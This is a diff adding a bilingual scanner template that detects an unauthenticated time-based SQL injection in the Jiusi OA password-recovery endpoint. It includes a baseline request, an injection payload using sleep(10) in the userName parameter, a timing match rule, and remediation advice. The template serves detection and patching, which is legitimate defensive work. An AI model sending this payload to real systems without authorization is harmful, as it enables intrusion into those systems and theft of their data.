@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-jsoa-recallpwd-time-sqli
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /jsoa/recallPasswordAjax.jsp
+    Headers: "Content-Type: application/x-www-form-urlencoded\nX-Requested-With: XMLHttpRequest"
+    PostData: userName=admin&userMail=admin%40qq.com&type=getCode
+    AdditionalParams: ''
+    Remark: 基线包：正常找回密码请求，用于耗时比对
+    ExecuteCondition: ''
+  - Method: POST
+    Url: /jsoa/recallPasswordAjax.jsp
+    Headers: "Content-Type: application/x-www-form-urlencoded\nX-Requested-With: XMLHttpRequest"
+    PostData: userName=admin%27%20order%20by%20if(1%3D2,1,sleep(10))%23&userMail=admin%40qq.com&type=getCode
+    AdditionalParams: ''
+    Remark: 注入包：userName 闭合后注入 if(1=2,1,sleep(10))，基于基线耗时判定
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    BaselineIndex: 0
+    Target: body
+    Condition: gt_baseline
+    Content: '8000'
+    DeltaMs: 8000
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: ''
+Lang:
+  - java
+Tags:
+  - sqli
+  - time-based
+  - oa
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 九思 OA recallPasswordAjax 前台时间盲注（基线耗时比对）
+    Description: |
+      九思协同办公系统（jsoa）前台找回密码接口 /jsoa/recallPasswordAjax.jsp 的 userName
+      参数未过滤直接拼入 SQL，无需登录即可时间盲注。
+      判定依据（**基线耗时比对**）：第 0 步发送正常请求作基线，第 1 步注入
+      sleep(10)；仅当注入请求比基线慢 8 秒以上才判定（自适应网络）。
+      已知边界：时间盲注会给目标加 10 秒延迟压力；平台会在任务结束时复验，仍命中才保留。
+    Solution: |
+      userName 参数做类型与字符白名单校验；SQL 参数化；限制找回密码接口的访问频率。
+  en:
+    Name: Jiusi OA recallPasswordAjax Unauthenticated Time-based SQL Injection (Baseline)
+    Description: |
+      The userName parameter of the Jiusi OA password-recovery endpoint
+      /jsoa/recallPasswordAjax.jsp is concatenated into SQL unfiltered, enabling
+      unauthenticated time-based blind injection.
+      Detection (baseline timing): step 0 sends a normal request as baseline, step 1
+      injects sleep(10); a hit requires the injected request to be 8+ seconds slower
+      (network-adaptive).
+      Known limits: the sleep adds 10s load; the platform re-verifies time-based hits at
+      task end, keeping only reproducible ones.
+    Solution: |
+      Validate userName against a type/character whitelist; parameterize SQL; rate-limit
+      the recovery endpoint.
